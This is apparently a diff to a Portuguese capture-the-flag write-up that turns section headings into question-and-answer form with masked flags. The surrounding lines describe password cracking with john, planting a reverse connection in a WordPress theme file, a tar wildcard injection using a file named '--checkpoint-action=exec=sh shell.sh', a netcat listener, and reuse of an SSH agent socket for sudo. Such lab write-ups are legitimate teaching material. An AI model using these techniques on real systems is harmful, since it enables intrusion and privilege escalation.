@@ -37,7 +37,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt kyle.hash
 john --show kyle.hash
 ```
 
-## 3. Shell no WordPress e flag de usuário
+## Pergunta 1 - What is user.txt?
 
 Entre em `/wp-admin` como `kyle`. No editor de tema, altere uma página PHP do tema ativo, por exemplo `404.php`, para executar uma conexão reversa com a Kali. Acrescente ao começo do arquivo:
 
@@ -65,7 +65,9 @@ touch -- '--checkpoint-action=exec=sh shell.sh'
 
 Em outro terminal, abra `nc -lvnp 4445` e espere o próximo disparo da tarefa. A sessão recebida pertence a `kyle`; leia `/home/kyle/user.txt`. Remova os arquivos `--checkpoint*` depois de obter a sessão para que a rotina não abra shells adicionais.
 
-## 4. Agente SSH, sudo e flag de root
+Resposta: `THM{SSR...}`
+
+## Pergunta 2 - What is root.txt?
 
 Verifique a configuração de PAM para `sudo` e encontre o socket do agente SSH de `kyle`:
 
@@ -79,12 +81,7 @@ sudo -l
 
 O agente com uma chave autorizada satisfaz a autenticação de `sudo`. Se `ssh-add -l` não mostrar a identidade de `kyle`, escolha o socket correto antes de prosseguir. Leia `/root/root.txt`, envie as duas flags e encerre a Lab Machine.
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| - | 1 | What is user.txt? | `THM{SSR...}` |
-| - | 2 | What is root.txt? | `THM{STE...}` |
+Resposta: `THM{STE...}`
 
 ## Arquivos auxiliares
 
